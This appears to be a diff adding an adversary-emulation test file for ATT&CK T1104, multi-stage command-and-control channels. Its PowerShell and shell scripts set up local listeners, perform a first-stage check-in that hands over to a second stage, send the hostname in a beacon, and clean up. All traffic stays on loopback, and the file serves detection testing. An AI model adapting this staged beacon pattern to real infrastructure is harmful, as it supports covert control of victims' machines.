@@ -1,0 +1,221 @@
+attack_technique: T1104
+display_name: Multi-Stage Channels
+tactics:
+  - command-and-control
+description: 'Adversaries split C2 into stages: a first-stage channel checks the victim and passes it on to different
+  infrastructure for the full implant, so losing one stage doesn''t expose the other.'
+defenses:
+  - Correlating a host's contacts with rare destinations over time, not one connection at a time.
+tests:
+  - id: edbc5986-2548-5bd9-8f9f-f4241bc190fb
+    name: First-stage check-in hands over to a second-stage server (Windows)
+    description: 'Checks in to a first-stage listener, which answers with the address of a second-stage server,
+      and then talks to that second server: the staged C2 where a light first stage decides whether to hand over
+      to the full implant''s infrastructure. Both stages are the test''s own listeners on 127.0.0.1.'
+    source:
+      type: original
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      port:
+        description: Port on 127.0.0.1 for the test's own listener (nothing else should use it).
+        type: integer
+        default: 18217
+      stage2_port:
+        description: Port on 127.0.0.1 for the second-stage listener.
+        type: integer
+        default: 18218
+    execute:
+      shell: powershell
+      command: |
+        $d = "$env:TEMP\simtest-T1104"
+        Remove-Item $d -Recurse -Force -ErrorAction SilentlyContinue
+        New-Item -ItemType Directory $d -Force | Out-Null
+        Set-Content "$d\listener.ps1" @'
+        param([int]$Port, [string]$Out)
+        New-Item -ItemType Directory $Out -Force | Out-Null
+        $map = @{}
+        $rf = Join-Path (Split-Path $Out) "responses.json"
+        if (Test-Path $rf) { (Get-Content $rf -Raw | ConvertFrom-Json).PSObject.Properties | ForEach-Object { $map[$_.Name] = [string]$_.Value } }
+        $l = New-Object Net.Sockets.TcpListener([Net.IPAddress]::Loopback, $Port)
+        $l.Start()
+        Set-Content (Join-Path $Out "ready") ""
+        $n = 0
+        while ($true) {
+          $c = $l.AcceptTcpClient()
+          try {
+            $s = $c.GetStream(); $s.ReadTimeout = 5000
+            $buf = New-Object byte[] 65536; $ms = New-Object IO.MemoryStream; $hdrEnd = -1
+            while ($hdrEnd -lt 0) {
+              $r = $s.Read($buf, 0, $buf.Length); if ($r -le 0) { break }; $ms.Write($buf, 0, $r)
+              $hdrEnd = [Text.Encoding]::ASCII.GetString($ms.ToArray()).IndexOf("`r`n`r`n")
+            }
+            if ($hdrEnd -lt 0) { $c.Close(); continue }
+            $head = [Text.Encoding]::ASCII.GetString($ms.ToArray(), 0, $hdrEnd)
+            $cl = 0; if ($head -match "(?im)^Content-Length:\s*(\d+)") { $cl = [int]$Matches[1] }
+            while ($ms.Length -lt $hdrEnd + 4 + $cl) { $r = $s.Read($buf, 0, $buf.Length); if ($r -le 0) { break }; $ms.Write($buf, 0, $r) }
+            $all = $ms.ToArray(); $n++
+            $lines = $head -split "`r`n"
+            $info = ($lines | Where-Object { $_ -match "^(Host|User-Agent):" }) -join " | "
+            Add-Content (Join-Path $Out "requests.log") "$($lines[0]) | $info | body $($all.Length - $hdrEnd - 4) bytes"
+            $bodyLen = $all.Length - $hdrEnd - 4
+            $body = New-Object byte[] $bodyLen
+            if ($bodyLen -gt 0) { [Array]::Copy($all, $hdrEnd + 4, $body, 0, $bodyLen) }
+            [IO.File]::WriteAllBytes((Join-Path $Out "body-$n.bin"), $body)
+            $path = ($lines[0] -split " ")[1] -replace "\?.*$", ""
+            $reply = if ($map.ContainsKey($path)) { $map[$path] } else { "ok" }
+            $rb = [Text.Encoding]::ASCII.GetBytes($reply)
+            $hb = [Text.Encoding]::ASCII.GetBytes("HTTP/1.1 200 OK`r`nContent-Type: text/plain`r`nContent-Length: $($rb.Length)`r`nConnection: close`r`n`r`n")
+            $s.Write($hb, 0, $hb.Length); $s.Write($rb, 0, $rb.Length)
+          } catch { } finally { $c.Close() }
+        }
+        '@
+        Set-Content "$d\responses.json" '{"/stage1": "127.0.0.1:#{stage2_port}"}'
+        $lp = Start-Process powershell.exe -ArgumentList "-NoProfile -ExecutionPolicy Bypass -File `"$d\listener.ps1`" -Port #{port} -Out `"$d\rx`"" -PassThru -WindowStyle Hidden
+        Set-Content "$d\listener.pid" $lp.Id
+        foreach ($i in 1..40) { if (Test-Path "$d\rx\ready") { break }; Start-Sleep -Milliseconds 250 }
+        if (-not (Test-Path "$d\rx\ready")) { Write-Error "the test listener did not start"; exit 1 }
+        $lp = Start-Process powershell.exe -ArgumentList "-NoProfile -ExecutionPolicy Bypass -File `"$d\listener.ps1`" -Port #{stage2_port} -Out `"$d\rx2`"" -PassThru -WindowStyle Hidden
+        Set-Content "$d\listener2.pid" $lp.Id
+        foreach ($i in 1..40) { if (Test-Path "$d\rx2\ready") { break }; Start-Sleep -Milliseconds 250 }
+        if (-not (Test-Path "$d\rx2\ready")) { Write-Error "the test listener did not start"; exit 1 }
+
+        try { $next = (Invoke-WebRequest -Uri "http://127.0.0.1:#{port}/stage1?host=$env:COMPUTERNAME" -UseBasicParsing -TimeoutSec 10).Content.Trim() } catch { Write-Error "first stage failed: $_"; exit 1 }
+        Write-Output "first stage says: continue at $next"
+        $h, $p = $next.Split(":"); if ($h -ne "127.0.0.1") { Write-Error "unexpected second-stage address $next"; exit 1 }
+        try { Invoke-WebRequest -Uri "http://127.0.0.1:$p/stage2" -Method Post -Body "simtest-beacon stage2 $env:COMPUTERNAME" -UseBasicParsing -TimeoutSec 10 | Out-Null } catch { Write-Error "second stage failed: $_"; exit 1 }
+        Stop-Process -Id (Get-Content "$d\listener.pid") -Force -ErrorAction SilentlyContinue
+        Stop-Process -Id (Get-Content "$d\listener2.pid") -Force -ErrorAction SilentlyContinue
+
+        if (-not (Select-String -Path "$d\rx\requests.log" -Pattern "^GET /stage1" -Quiet) -or -not (Select-String -Path "$d\rx2\requests.log" -Pattern "^POST /stage2" -Quiet)) { exit 1 }
+        Write-Output "both stages were reached"
+        exit 0
+    success_criteria: The first stage is contacted, its answer gives the second stage, and the second stage receives
+      the check-in.
+    cleanup:
+      shell: powershell
+      command: |
+        $d = "$env:TEMP\simtest-T1104"
+        Get-ChildItem $d -Filter *.pid -ErrorAction SilentlyContinue | ForEach-Object { Stop-Process -Id (Get-Content $_.FullName) -Force -ErrorAction SilentlyContinue }
+        Start-Sleep -Seconds 1
+        Remove-Item $d -Recurse -Force -ErrorAction SilentlyContinue
+      verify: |
+        $d = "$env:TEMP\simtest-T1104"
+        if (Get-CimInstance Win32_Process -Filter "Name='powershell.exe'" | Where-Object { $_.CommandLine -like "*$d*" }) { exit 1 }
+        if (Test-Path $d) { exit 1 }
+        exit 0
+    analyst_notes:
+      triage: A process contacting one rare host and shortly afterwards a different rare host or port, with the
+        second address appearing in the first response.
+      false_positives: Update checkers, monitoring agents and developer tools poll services too. Scripting engines
+        doing it on a schedule, to hosts nobody else contacts, are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1104/
+  - id: fa61730a-af46-5a3d-ab75-fb69cc440400
+    name: First-stage check-in hands over to a second-stage server (Linux, macOS)
+    description: 'Checks in to a first-stage listener, which answers with the address of a second-stage server,
+      and then talks to that second server: the staged C2 where a light first stage decides whether to hand over
+      to the full implant''s infrastructure. Both stages are the test''s own listeners on 127.0.0.1.'
+    source:
+      type: original
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      port:
+        description: Port on 127.0.0.1 for the test's own listener (nothing else should use it).
+        type: integer
+        default: 18217
+      stage2_port:
+        description: Port on 127.0.0.1 for the second-stage listener.
+        type: integer
+        default: 18218
+    dependencies:
+      - check: command -v python3 >/dev/null 2>&1 && command -v curl >/dev/null 2>&1
+        shell: sh
+        description: python3 (for the test's local listener) and curl are installed
+    execute:
+      shell: sh
+      command: |
+        d=/tmp/simtest-T1104
+        rm -rf "$d"; mkdir -p "$d" || exit 1
+        cat > "$d/listener.py" <<'PYEOF'
+        import http.server, json, os, sys
+        port, out = int(sys.argv[1]), sys.argv[2]
+        os.makedirs(out, exist_ok=True)
+        resp_file = os.path.join(os.path.dirname(out), "responses.json")
+        responses = json.load(open(resp_file)) if os.path.exists(resp_file) else {}
+        count = [0]
+        class H(http.server.BaseHTTPRequestHandler):
+            def _handle(self):
+                n = int(self.headers.get("Content-Length") or 0)
+                body = self.rfile.read(n) if n else b""
+                count[0] += 1
+                with open(os.path.join(out, "requests.log"), "a") as f:
+                    f.write("%s %s | Host: %s | User-Agent: %s | body %d bytes\n" % (
+                        self.command, self.path, self.headers.get("Host"), self.headers.get("User-Agent"), len(body)))
+                with open(os.path.join(out, "body-%d.bin" % count[0]), "wb") as f:
+                    f.write(body)
+                reply = str(responses.get(self.path.split("?")[0], "ok")).encode()
+                self.send_response(200)
+                self.send_header("Content-Type", "text/plain")
+                self.send_header("Content-Length", str(len(reply)))
+                self.end_headers()
+                self.wfile.write(reply)
+            do_GET = do_POST = do_PUT = _handle
+            def log_message(self, *args):
+                pass
+        server = http.server.HTTPServer(("127.0.0.1", port), H)
+        open(os.path.join(out, "ready"), "w").close()
+        server.serve_forever()
+        PYEOF
+        printf '%s' '{"/stage1": "127.0.0.1:#{stage2_port}"}' > "$d/responses.json"
+        ( python3 "$d/listener.py" "#{port}" "$d/rx" > "$d/rx.log" 2>&1 < /dev/null & echo $! > "$d/listener.pid" )
+        i=0; while [ ! -f "$d/rx/ready" ] && [ $i -lt 40 ]; do sleep 0.25; i=$((i+1)); done
+        [ -f "$d/rx/ready" ] || { echo "the test listener did not start"; cat "$d/rx.log"; exit 1; }
+        ( python3 "$d/listener.py" "#{stage2_port}" "$d/rx2" > "$d/rx2.log" 2>&1 < /dev/null & echo $! > "$d/listener2.pid" )
+        i=0; while [ ! -f "$d/rx2/ready" ] && [ $i -lt 40 ]; do sleep 0.25; i=$((i+1)); done
+        [ -f "$d/rx2/ready" ] || { echo "the test listener did not start"; cat "$d/rx2.log"; exit 1; }
+
+        next=$(curl -fsS --max-time 10 "http://127.0.0.1:#{port}/stage1?host=$(hostname)") || exit 1
+        echo "first stage says: continue at $next"
+        [ "${next%%:*}" = 127.0.0.1 ] || { echo "unexpected second-stage address $next"; exit 1; }
+        curl -fsS --max-time 10 --data "simtest-beacon stage2 $(hostname)" "http://127.0.0.1:${next##*:}/stage2" > /dev/null || exit 1
+        kill "$(cat "$d/listener.pid")" 2>/dev/null
+        kill "$(cat "$d/listener2.pid")" 2>/dev/null
+
+        grep -q "GET /stage1" "$d/rx/requests.log" && grep -q "POST /stage2" "$d/rx2/requests.log" || exit 1
+        echo "both stages were reached"
+    success_criteria: The first stage is contacted, its answer gives the second stage, and the second stage receives
+      the check-in.
+    cleanup:
+      shell: sh
+      command: |
+        d=/tmp/simtest-T1104
+        for f in "$d"/*.pid; do [ -f "$f" ] && kill "$(cat "$f")" 2>/dev/null; done
+        sleep 1
+        rm -rf "$d"
+      verify: '[ ! -e /tmp/simtest-T1104 ]'
+    analyst_notes:
+      triage: A process contacting one rare host and shortly afterwards a different rare host or port, with the
+        second address appearing in the first response.
+      false_positives: Update checkers, monitoring agents and developer tools poll services too. Scripting engines
+        doing it on a schedule, to hosts nobody else contacts, are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1104/
